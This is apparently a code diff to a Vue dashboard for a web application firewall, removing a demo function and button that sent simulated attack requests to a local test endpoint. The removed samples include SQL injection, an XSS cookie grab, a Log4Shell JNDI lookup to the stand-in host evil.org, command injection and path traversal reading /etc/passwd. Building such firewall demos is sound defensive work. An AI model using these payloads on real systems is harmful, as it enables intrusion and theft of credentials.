@@ -8,7 +8,6 @@ import AttackDonutChart from '@/components/AttackDonutChart.vue'
 
 const currentHours = ref(6)
 const overview = ref<DashboardOverview | null>(null)
-const demoRunning = ref(false)
 let pollTimer: ReturnType<typeof setInterval> | null = null
 
 const driverLabelMap: Record<string, string> = {
@@ -47,64 +46,6 @@ async function quickBanIP(ip: string) {
   }
 }
 
-async function runDemoBurst() {
-  demoRunning.value = true
-  try {
-    const samples = [
-      {
-        client_ip: '198.51.100.42',
-        host: 'shop.demo.local',
-        method: 'GET',
-        uri: "/api/goods?id=1' UNION SELECT 1,username,password FROM admin_users--",
-        headers: { 'User-Agent': 'Mozilla/5.0' },
-        record_to_db: true,
-      },
-      {
-        client_ip: '203.0.113.19',
-        host: 'portal.demo.local',
-        method: 'GET',
-        uri: '/search?q=<svg/onload=alert(document.cookie)>',
-        headers: { 'User-Agent': 'Mozilla/5.0' },
-        record_to_db: true,
-      },
-      {
-        client_ip: '192.0.2.77',
-        host: 'api.demo.local',
-        method: 'POST',
-        uri: '/api/cmd',
-        headers: { 'User-Agent': '${jndi:ldap://evil.org/exp}' },
-        body: 'cmd=;cat /etc/passwd',
-        record_to_db: true,
-      },
-      {
-        client_ip: '198.51.100.99',
-        host: 'shop.demo.local',
-        method: 'GET',
-        uri: '/static/../../../../etc/passwd',
-        headers: { 'User-Agent': 'sqlmap/1.8.2' },
-        record_to_db: true,
-      },
-      {
-        client_ip: '203.0.113.205',
-        host: 'admin.demo.local',
-        method: 'GET',
-        uri: '/.git/config',
-        headers: { 'User-Agent': 'nuclei - Open-source project' },
-        record_to_db: true,
-      },
-    ]
-    for (const s of samples) {
-      await api('/api/v1/waf/simulate', { method: 'POST', body: s })
-    }
-    toast('已注入 5 类典型 Web 攻击演练报文，正在刷新大屏指标！')
-    setTimeout(loadOverview, 650)
-  } catch (err: any) {
-    toast(err.message, 'error')
-  } finally {
-    demoRunning.value = false
-  }
-}
-
 onMounted(() => {
   loadOverview()
   pollTimer = setInterval(loadOverview, 10000)
@@ -128,7 +69,7 @@ onUnmounted(() => {
         </span>
         <span v-else class="badge badge-warning">
           <span class="dot dot-amber"></span>
-          待挂载 Linux Nginx 模块（当前可用在线仿真测试全链路）
+          未连接 Nginx 动态模块
         </span>
         &nbsp;·&nbsp; 主数据库：
         <span class="badge badge-info">{{ (overview.database_driver || 'sqlite').toUpperCase() }}</span>
@@ -140,9 +81,6 @@ onUnmounted(() => {
         </span>
       </div>
       <div style="display: flex; gap: 8px">
-        <button class="btn btn-sm btn-primary" :disabled="demoRunning" @click="runDemoBurst">
-          {{ demoRunning ? '演练流量注入中...' : '⚡ 一键发送模拟攻击演练' }}
-        </button>
         <button class="btn btn-sm" @click="loadOverview">刷新数据</button>
       </div>
     </div>
